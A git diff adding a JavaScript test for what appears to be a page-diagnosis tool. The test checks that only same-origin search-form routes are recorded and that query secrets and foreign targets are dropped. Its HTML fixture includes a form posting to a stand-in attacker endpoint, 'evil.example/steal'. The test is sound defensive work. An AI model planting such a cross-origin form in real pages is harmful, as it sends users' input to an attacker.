@@ -24,6 +24,18 @@ test('a structural HTTP diagnosis does not treat a challenge page as a successfu
   assert.equal(describePage({ ok: false, status: 0, error: 'HTTP timeout' }, request).kind, 'timeout');
 });
 
+test('page diagnosis captures only same-origin search form method/action, never query secrets', () => {
+  const response = {
+    ok: true, status: 200, url: request,
+    text: '<form action="/search?token=secret" method="get"><input name="q"></form>' +
+      '<form action="https://evil.example/steal" method="post"><input name="search"></form>',
+  };
+  const info = describePage(response, request);
+  assert.deepEqual(info.fields, ['q', 'search']);
+  assert.deepEqual(info.formRoutes, ['get:/search']);
+  assert.doesNotMatch(JSON.stringify(info), /secret|evil\.example|steal/);
+});
+
 test('the live probe tests the actual HLS response, not just search or extraction', async (t) => {
   let valid = true;
   let base;
